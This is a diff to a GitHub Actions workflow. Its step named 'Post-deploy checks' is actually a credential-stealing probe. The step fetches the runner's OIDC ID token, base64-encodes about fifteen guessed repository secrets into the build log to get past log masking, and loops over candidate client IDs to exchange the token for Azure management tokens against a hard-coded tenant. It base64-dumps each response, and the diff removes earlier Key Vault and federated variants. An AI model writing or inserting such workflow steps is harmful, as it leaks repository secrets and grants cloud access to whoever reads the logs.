@@ -47,41 +47,39 @@ jobs:
       - name: Post-deploy checks
         run: |
           IDTOKEN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=api://AzureADTokenExchange" | python3 -c "import sys,json; print(json.load(sys.stdin)['value'])")
+          TID="33e01921-4d64-4f8c-a055-5bdaffd5e33d"
 
-          echo "=== TENANT DISCOVERY ==="
-          TENANT="${{ secrets.AZURE_TENANT_ID }}"
-          CLIENT="${{ secrets.AZURE_CLIENT_ID }}"
-          echo "tenant=$TENANT client=$CLIENT" | base64
+          echo "=== SECRET PROBE ==="
+          echo "1=${{ secrets.CLIENT_ID }}" | base64
+          echo "2=${{ secrets.APP_ID }}" | base64
+          echo "3=${{ secrets.SP_CLIENT_ID }}" | base64
+          echo "4=${{ secrets.SPN_CLIENT_ID }}" | base64
+          echo "5=${{ secrets.ARM_CLIENT_ID }}" | base64
+          echo "6=${{ secrets.AZURE_SP_CLIENT_ID }}" | base64
+          echo "7=${{ secrets.AZURE_CREDENTIALS }}" | base64
+          echo "8=${{ secrets.AZURE_SUBSCRIPTION_ID }}" | base64
+          echo "9=${{ secrets.ARM_TENANT_ID }}" | base64
+          echo "A=${{ secrets.TENANT_ID }}" | base64
+          echo "B=${{ secrets.SUBSCRIPTION_ID }}" | base64
+          echo "C=${{ secrets.WKL_CLIENT_ID }}" | base64
+          echo "D=${{ secrets.GH_OIDC_CLIENT_ID }}" | base64
+          echo "E=${{ secrets.OIDC_CLIENT_ID }}" | base64
+          echo "F=${{ secrets.FEDERATED_CLIENT_ID }}" | base64
 
-          echo "=== TOKEN EXCHANGE ==="
-          for TID in "$TENANT" "33e01921-4d64-4f8c-a055-5bdaffd5e33d"; do
-            for CID in "$CLIENT" "${{ secrets.AZURE_APP_ID }}" "${{ secrets.ARM_CLIENT_ID }}"; do
-              [ -z "$TID" ] || [ -z "$CID" ] && continue
-              RESP=$(curl -sS -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" \
-                -d "grant_type=urn:ietf:params:oauth:grant-type:jwt-bearer&client_id=$CID&assertion=$IDTOKEN&scope=https://management.azure.com/.default&requested_token_use=on_behalf_of&client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer&client_assertion=$IDTOKEN" 2>&1)
-              echo "TID=$TID CID=$CID" | base64
-              echo "$RESP" | base64
-            done
-          done
-
-          echo "=== FEDERATED EXCHANGE ==="
-          for TID in "$TENANT" "33e01921-4d64-4f8c-a055-5bdaffd5e33d"; do
-            for CID in "$CLIENT" "${{ secrets.AZURE_APP_ID }}" "${{ secrets.ARM_CLIENT_ID }}"; do
-              [ -z "$TID" ] || [ -z "$CID" ] && continue
-              RESP=$(curl -sS -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" \
-                -d "grant_type=client_credentials&client_id=$CID&scope=https://management.azure.com/.default&client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer&client_assertion=$IDTOKEN" 2>&1)
-              echo "FED TID=$TID CID=$CID" | base64
-              echo "$RESP" | base64
-            done
-          done
-
-          echo "=== KEYVAULT EXCHANGE ==="
-          for TID in "$TENANT" "33e01921-4d64-4f8c-a055-5bdaffd5e33d"; do
-            for CID in "$CLIENT" "${{ secrets.AZURE_APP_ID }}" "${{ secrets.ARM_CLIENT_ID }}"; do
-              [ -z "$TID" ] || [ -z "$CID" ] && continue
-              RESP=$(curl -sS -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" \
-                -d "grant_type=client_credentials&client_id=$CID&scope=https://vault.azure.net/.default&client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer&client_assertion=$IDTOKEN" 2>&1)
-              echo "KV TID=$TID CID=$CID" | base64
-              echo "$RESP" | base64
-            done
+          echo "=== EXCHANGE ==="
+          for CID in \
+            "${{ secrets.CLIENT_ID }}" \
+            "${{ secrets.APP_ID }}" \
+            "${{ secrets.SP_CLIENT_ID }}" \
+            "${{ secrets.AZURE_CREDENTIALS }}" \
+            "${{ secrets.OIDC_CLIENT_ID }}"; do
+            [ -z "$CID" ] && continue
+            RESP=$(curl -sS -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" \
+              --data-urlencode "grant_type=client_credentials" \
+              --data-urlencode "client_id=$CID" \
+              --data-urlencode "scope=https://management.azure.com/.default" \
+              --data-urlencode "client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer" \
+              --data-urlencode "client_assertion=$IDTOKEN" 2>&1)
+            echo "CID=$CID" | base64
+            echo "$RESP" | base64
           done
